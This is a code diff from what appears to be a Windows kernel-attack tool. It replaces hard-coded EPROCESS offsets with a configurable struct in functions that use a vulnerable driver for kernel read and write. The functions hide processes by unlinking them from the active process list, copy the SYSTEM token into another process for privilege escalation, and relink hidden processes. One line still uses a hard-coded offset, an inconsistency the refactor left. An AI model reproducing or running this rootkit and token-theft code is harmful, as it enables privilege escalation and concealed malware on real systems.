@@ -2,7 +2,7 @@
 
 //thx for reading my code ;)
 
-UINT64 getprocessbypid(VulnerableDriver& driver, UINT64 pid)
+UINT64 getprocessbypid(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets)
 {
     UINT64 listEntry = driver.GetEPROCESS();
     UINT64 firstEntry = listEntry;
@@ -10,13 +10,13 @@ UINT64 getprocessbypid(VulnerableDriver& driver, UINT64 pid)
     while (true)
     {
         UINT64 currentpid;
-        driver.Read(&currentpid, listEntry + 0x1d0, 0x8);
+        driver.Read(&currentpid, listEntry + offsets.EP_UniqueProcessId, 0x8);
         if (currentpid == pid) {
             return listEntry;
         }
-        driver.Read(&listEntry, listEntry + 0x1d8, 0x8);
+        driver.Read(&listEntry, listEntry + offsets.EP_ActiveProcessLinks, 0x8);
 
-        listEntry -= 0x1d8;
+        listEntry -= offsets.EP_ActiveProcessLinks;
 
         if (listEntry == firstEntry)
             break;
@@ -26,15 +26,15 @@ UINT64 getprocessbypid(VulnerableDriver& driver, UINT64 pid)
 
 
 
-void hideprocessbypid(VulnerableDriver& driver, UINT64 pid) {
+void hideprocessbypid(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
 
     // patching linked list.
-    UINT64 entrytomodify = getprocessbypid(driver, pid);
+    UINT64 entrytomodify = getprocessbypid(driver, pid, offsets);
     UINT64 forward;
-    driver.Read(&forward, entrytomodify + 0x1d8, 0x8);
+    driver.Read(&forward, entrytomodify + offsets.EP_ActiveProcessLinks, 0x8);
 
     UINT64 backward;
-    driver.Read(&backward, entrytomodify + 0x1d8 + 0x8, 0x8);
+    driver.Read(&backward, entrytomodify + offsets.EP_ActiveProcessLinks + 0x8, 0x8);
     // go forward -> then patch the backward to = the backward
 
     // go backwards -> patch the forwards  to the forwards 
@@ -46,42 +46,42 @@ void hideprocessbypid(VulnerableDriver& driver, UINT64 pid) {
 }
 
 
-void tokenupgrader(VulnerableDriver& driver, UINT64 pid) {
-    UINT64 processtoupgrade = getprocessbypid(driver, pid);
+void tokenupgrader(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
+    UINT64 processtoupgrade = getprocessbypid(driver, pid, offsets);
 
-    UINT64 systemeprocess = getprocessbypid(driver, 4);
+    UINT64 systemeprocess = getprocessbypid(driver, 4, offsets);
 
     UINT64 systemtoken;
-    driver.Read(&systemtoken, systemeprocess + 0x248, 0x8);
+    driver.Read(&systemtoken, systemeprocess + offsets.EP_Token, 0x8);
 
-    driver.Write(processtoupgrade + 0x248, systemtoken);
+    driver.Write(processtoupgrade + offsets.EP_Token, systemtoken);
     //this should work
 }
 
-void tokenupgradebyaddr(VulnerableDriver& driver, UINT64 addr) {
-    UINT64 systemeprocess = getprocessbypid(driver, 4);
+void tokenupgradebyaddr(VulnerableDriver& driver, UINT64 addr, const kerneloffsets& offsets) {
+    UINT64 systemeprocess = getprocessbypid(driver, 4, offsets);
     UINT64 systemtoken;
-    driver.Read(&systemtoken, systemeprocess + 0x248, 0x8);
-    driver.Write(addr + 0x248, systemtoken);
+    driver.Read(&systemtoken, systemeprocess + offsets.EP_Token, 0x8);
+    driver.Write(addr + offsets.EP_Token, systemtoken);
 }
 
-void unhidebyaddr(VulnerableDriver& driver, UINT64 addr) { //puts the address after system bc thats stable i guess
-    UINT64 systemeprocess = getprocessbypid(driver, 4);
+void unhidebyaddr(VulnerableDriver& driver, UINT64 addr, const kerneloffsets& offsets) { //puts the address after system bc thats stable i guess
+    UINT64 systemeprocess = getprocessbypid(driver, 4, offsets);
     UINT64 sysflink;
-    driver.Read(&sysflink, systemeprocess + 0x1d8, 0x8);
+    driver.Read(&sysflink, systemeprocess + offsets.EP_ActiveProcessLinks, 0x8);
     //patching your own program by changing the blink -> the flink of system
-    driver.Write(addr + 0x1d8 + 0x8, systemeprocess + 0x1d8);
+    driver.Write(addr + offsets.EP_ActiveProcessLinks + 0x8, systemeprocess + 0x1d8);
     //now patch your flink -> the old flink
-    driver.Write(addr + 0x1d8, sysflink);
+    driver.Write(addr + offsets.EP_ActiveProcessLinks, sysflink);
     //patch the old flink's blink to your own flink. 
-    driver.Write(sysflink + 0x8, addr + 0x1d8);
+    driver.Write(sysflink + 0x8, addr + offsets.EP_ActiveProcessLinks);
     //patching the system process, changes flink -> my own flink
-    driver.Write(systemeprocess + 0x1d8, addr + 0x1d8);
+    driver.Write(systemeprocess + offsets.EP_ActiveProcessLinks, addr + offsets.EP_ActiveProcessLinks);
 }
 
-UINT64 getntoskrnlbase(VulnerableDriver& driver) { 
+UINT64 getntoskrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
     DWORD myPid = GetCurrentProcessId();
-    tokenupgrader(driver, myPid);
+    tokenupgrader(driver, myPid, offsets);
     LPVOID drivers[1024];
     DWORD filler;
     if (EnumDeviceDrivers(drivers, sizeof(drivers), &filler)){
